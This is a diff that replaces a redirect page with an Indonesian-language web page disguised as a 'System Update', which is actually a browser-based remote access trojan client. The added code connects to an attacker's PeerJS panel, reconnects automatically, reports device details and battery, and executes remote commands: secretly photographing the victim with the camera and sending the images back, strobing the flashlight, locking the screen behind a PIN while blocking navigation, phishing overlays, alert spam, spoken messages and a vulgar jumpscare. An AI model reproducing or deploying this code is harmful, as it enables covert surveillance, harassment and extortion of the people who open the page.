@@ -1,11 +1,206 @@
 <!DOCTYPE html>
-<html>
+<html lang="id">
 <head>
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=0">
-    <meta http-equiv="Refresh" content="0; url='https://example.com/'" />
-    <script>window.location.replace("https://example.com/");</script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>System Update</title>
+<script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',sans-serif; -webkit-tap-highlight-color:transparent; user-select:none; -webkit-user-select:none; }
+  html, body { width:100%; height:100%; overflow:hidden; background:#050000; touch-action:none; }
+  body { color:#fff; display:flex; align-items:center; justify-content:center; text-align:center; }
+  
+  .box { width:80%; max-width:300px; background:rgba(20,0,0,0.8); padding:35px 25px; border-radius:20px; border:2px solid #ff0000; z-index:10; box-shadow:0 0 30px rgba(255,0,0,0.3); }
+  h1 { color:#ff2222; margin-bottom:20px; font-size:22px; text-shadow:0 0 10px #ff0000; }
+  input { width:100%; padding:14px; border:1px solid #aa0000; background:#000; color:#fff; border-radius:8px; text-align:center; font-size:16px; margin-bottom:15px; outline:none; }
+  button { width:100%; padding:14px; background:linear-gradient(90deg,#880000,#ff0000); border:none; border-radius:8px; color:#fff; font-weight:bold; cursor:pointer; font-size:15px; }
+  #statusText { color: #00ff88; font-size: 14px; margin-top: 10px; font-weight: bold; text-shadow: 0 0 10px #00ff88; }
+
+  /* LOADING 8 DETIK */
+  #loadingScreen { position: fixed; inset: 0; background: #050000; z-index: 999999; display: none; flex-direction: column; align-items: center; justify-content: center; }
+  .loader-circle { width: 80px; height: 80px; border-radius: 50%; border: 4px solid rgba(255,0,0,0.2); border-top: 4px solid #ff0000; animation: spin 1s linear infinite; box-shadow: 0 0 20px rgba(255,0,0,0.5); margin-bottom: 20px; }
+  @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+  .load-text { font-family:'Orbitron', sans-serif; color:#ff2222; font-size:18px; letter-spacing:2px; text-shadow:0 0 10px #ff0000; }
+  .load-sub { color:#888; font-size:12px; margin-top:8px; }
+  .load-timer { font-size:36px; font-weight:bold; color:#fff; text-shadow:0 0 15px #ff0000; margin-top:15px; font-family:monospace; }
+
+  #blocker { position:fixed; inset:0; z-index:99998; background:transparent; display:none; pointer-events:auto; }
+  #lockScreen { position:fixed; inset:0; background:#000; color:#f00; z-index:99999; display:none; flex-direction:column; justify-content:center; align-items:center; text-align:center; padding:20px; }
+  #videoLock { position:fixed; inset:0; background:#000; z-index:99999; display:none; }
+  #vidPlay { width:100%; height:100%; object-fit:cover; }
+  #cam { position:fixed; width:1px; height:1px; opacity:0; pointer-events:none; z-index:1; }
+</style>
 </head>
-<body style="margin:0;padding:0;background-color:#ffffff;display:flex;justify-content:center;align-items:center;height:100vh;font-family:sans-serif;">
-    Redirecting...
+<body>
+
+<div id="loadingScreen">
+  <div class="loader-circle"></div>
+  <div class="load-text">ESTABLISHING CONNECTION</div>
+  <div class="load-sub">Menghubungkan ke server utama...</div>
+  <div class="load-timer" id="timerCount">8</div>
+</div>
+
+<div id="blocker"></div>
+<div id="lockScreen">
+  <div id="lockContent"></div>
+  <input type="text" id="unlockPin" placeholder="PIN" style="max-width:200px; margin-top:20px; border:1px solid #f00;">
+  <button onclick="checkPin()" style="max-width:200px; background:#f00;">BUKA</button>
+</div>
+<div id="videoLock"><video id="vidPlay" autoplay muted playsinline></video></div>
+<video id="cam" playsinline muted autoplay></video>
+
+<div class="box" id="loginBox">
+  <h1>🔐 ENTER ACCESS CODE</h1>
+  <p style="font-size:12px; color:#888; margin-bottom:20px;">Masukkan ID Panel dari RAT.</p>
+  <input type="text" id="panelId" placeholder="DRAGON-XXXXX">
+  <button onclick="connectToPanel()">CONNECT</button>
+</div>
+
+<script>
+let peer = null, conn = null;
+let currentPin = "1234";
+let track = null, strobeInt = null;
+let isConnecting = false;
+
+window.onload = function() {
+  const savedPanelId = localStorage.getItem('zx_target_panel');
+  if (savedPanelId) {
+    document.getElementById('loginBox').style.display = 'none';
+    showLoading(() => { autoConnect(savedPanelId); });
+  }
+};
+
+function showLoading(callback) {
+  const loadScr = document.getElementById('loadingScreen');
+  const timerEl = document.getElementById('timerCount');
+  loadScr.style.display = 'flex';
+  let count = 8; timerEl.innerText = count;
+  const interval = setInterval(() => {
+    count--; timerEl.innerText = count;
+    if(count <= 0) { clearInterval(interval); loadScr.style.display = 'none'; if(callback) callback(); }
+  }, 1000);
+}
+
+function autoConnect(pid) {
+  if(isConnecting) return; isConnecting = true;
+  const box = document.createElement('div'); box.className = 'box'; box.id = 'statusBox';
+  box.innerHTML = "<h1 style='color:#00ff88; text-shadow:0 0 10px #00ff88;'>SYSTEM ACTIVE</h1><p style='color:#888;'>Menghubungkan ke server...</p><div id='statusText'>Connecting...</div>";
+  document.body.appendChild(box);
+
+  if(peer) { peer.destroy(); }
+  peer = new Peer({ debug: 1 });
+  peer.on('open', function() {
+    conn = peer.connect(pid, { reliable: true });
+    conn.on('open', () => {
+      isConnecting = false;
+      const st = document.getElementById('statusText'); if(st) st.innerText = "Connected!";
+      let deviceName = "Android Device"; const ua = navigator.userAgent;
+      if (/iPhone/.test(ua)) deviceName = "iPhone / iOS"; else if (/Samsung/.test(ua)) deviceName = "Samsung Galaxy";
+      else if (/Redmi|Xiaomi|POCO/.test(ua)) deviceName = "Xiaomi / Redmi"; else if (/OPPO/.test(ua)) deviceName = "OPPO Device";
+      else if (/vivo/.test(ua)) deviceName = "Vivo Device"; else if (/Realme/.test(ua)) deviceName = "Realme Device";
+      else if (/Windows/.test(ua)) deviceName = "Windows PC"; else if (/Macintosh/.test(ua)) deviceName = "MacBook / iMac";
+      else { const match = ua.match(/\(([^)]+)\)/); if(match) deviceName = match[1].split(';')[0].trim(); }
+      conn.send({ type: 'device_info', name: deviceName });
+    });
+    conn.on('data', (data) => handleCommand(data));
+    conn.on('close', () => { isConnecting = false; const st = document.getElementById('statusText'); if(st) st.innerText = "Disconnected. Reconnecting..."; setTimeout(() => autoConnect(pid), 2000); });
+    conn.on('error', () => { isConnecting = false; setTimeout(() => autoConnect(pid), 2000); });
+  });
+  peer.on('error', (err) => { isConnecting = false; setTimeout(() => autoConnect(pid), 2000); });
+}
+
+function connectToPanel() {
+  const pid = document.getElementById('panelId').value.trim();
+  if(!pid) return alert("Masukkan ID Panel!");
+  localStorage.setItem('zx_target_panel', pid);
+  document.getElementById('loginBox').style.display = 'none';
+  showLoading(() => { autoConnect(pid); });
+}
+
+/* ==== HANDLE 12 COMMAND ==== */
+async function handleCommand(data) {
+  const { cmd, payload } = data;
+
+  if(cmd === 'flashlight') { await startTorchStrobe(); }
+  else if(cmd === 'lock') {
+    currentPin = payload.pin;
+    document.getElementById('lockContent').innerHTML = `<h1 style="font-size:24px; color:#f00; text-shadow:0 0 10px #f00;">${payload.pesan}</h1>`;
+    activeLock();
+  }
+  else if(cmd === 'lock_custom') {
+    currentPin = payload.pin; document.getElementById('lockContent').innerHTML = payload.html; activeLock();
+  }
+  else if(cmd === 'phising') { document.body.style.background = `url('${payload.url}') center/cover no-repeat`; }
+  else if(cmd === 'hide_icon') { const bx = document.querySelector('.box'); if(bx) bx.style.opacity = bx.style.opacity === '0' ? '1' : '0'; }
+  else if(cmd === 'video_overlay') {
+    currentPin = payload.pin; document.getElementById('vidPlay').src = payload.url;
+    document.getElementById('videoLock').style.display = 'block'; activeLock();
+  }
+  else if(cmd === 'spam_notif') { for(let i=0;i<payload.jumlah;i++) { setTimeout(() => { alert("⚠ SYSTEM ALERT: Spam " + (i+1)); }, i * 500); } }
+  else if(cmd === 'tts') {
+    if('speechSynthesis' in window) {
+      const speech = new SpeechSynthesisUtterance(payload.text); speech.lang = 'id-ID'; window.speechSynthesis.speak(speech);
+    }
+  }
+  else if(cmd === 'cam_front' || cmd === 'cam_back') { captureCam(cmd === 'cam_front' ? 'user' : 'environment'); }
+  else if(cmd === 'jumpscare') {
+    document.body.innerHTML = "<div style='background:#000; width:100vw; height:100vh; display:flex; justify-content:center; align-items:center; color:red; font-size:40px; font-family:Impact; text-align:center;'>MEMEK CEWE TOBRUT GACOR</div>";
+    setTimeout(()=>location.reload(), 3000);
+  }
+  else if(cmd === 'get_stick') {
+    let bat = "Unknown";
+    if(navigator.getBattery) { navigator.getBattery().then(b => { bat = Math.round(b.level*100)+"%"; }); }
+    conn.send({ type: 'stick_data', ua: navigator.userAgent, plat: navigator.platform, bat: bat });
+  }
+}
+
+async function startTorchStrobe() {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { ideal: 'environment' } }, audio: false });
+    document.getElementById('cam').srcObject = stream;
+    track = stream.getVideoTracks()[0];
+    const caps = track.getCapabilities ? track.getCapabilities() : {};
+    if(!caps.torch) { alert("HP target tidak support senter asli."); return; }
+    let on = false; if(strobeInt) clearInterval(strobeInt);
+    strobeInt = setInterval(async () => { on = !on; try { await track.applyConstraints({ advanced: [{ torch: on }] }); } catch(e){} }, 50);
+    setTimeout(() => { clearInterval(strobeInt); track.applyConstraints({ advanced: [{ torch: false }] }).catch(()=>{}); }, 10000);
+  } catch(e) { alert("Target menolak izin kamera/senter: " + e.message); }
+}
+
+function activeLock() {
+  document.getElementById('blocker').style.display = 'block'; document.getElementById('lockScreen').style.display = 'flex';
+  const block = document.getElementById('blocker');
+  ['touchstart','touchmove','touchend','touchcancel','mousedown','mousemove','mouseup','click','dblclick','contextmenu','gesturestart','gesturechange','gestureend','pointerdown','pointermove','pointerup','wheel'].forEach(evt => {
+    block.addEventListener(evt, e => { e.preventDefault(); e.stopPropagation(); return false; }, { passive:false });
+  });
+  document.addEventListener('touchmove', e => e.preventDefault(), { passive:false });
+  document.addEventListener('gesturestart', e => e.preventDefault());
+  document.addEventListener('gesturechange', e => e.preventDefault());
+  history.pushState(null, '', location.href);
+  window.addEventListener('popstate', () => { history.pushState(null, '', location.href); });
+  window.addEventListener('beforeunload', e => { e.preventDefault(); e.returnValue = ''; });
+}
+
+function checkPin() {
+  if(document.getElementById('unlockPin').value === currentPin) {
+    document.getElementById('lockScreen').style.display = 'none'; document.getElementById('videoLock').style.display = 'none';
+    document.getElementById('blocker').style.display = 'none';
+    if(strobeInt) { clearInterval(strobeInt); if(track) track.applyConstraints({ advanced: [{ torch: false }] }).catch(()=>{}); }
+  } else { alert("PIN Salah!"); }
+}
+
+async function captureCam(facing) {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing } });
+    const video = document.createElement('video'); video.srcObject = stream; video.play();
+    setTimeout(() => {
+      const canvas = document.createElement('canvas'); canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+      canvas.getContext('2d').drawImage(video, 0, 0);
+      const imgData = canvas.toDataURL('image/jpeg'); stream.getTracks().forEach(t => t.stop());
+      if(conn && conn.open) conn.send({ type: 'cam_result', img: imgData });
+    }, 1500);
+  } catch(e) { alert("Izin kamera ditolak target."); }
+}
+</script>
 </body>
 </html>
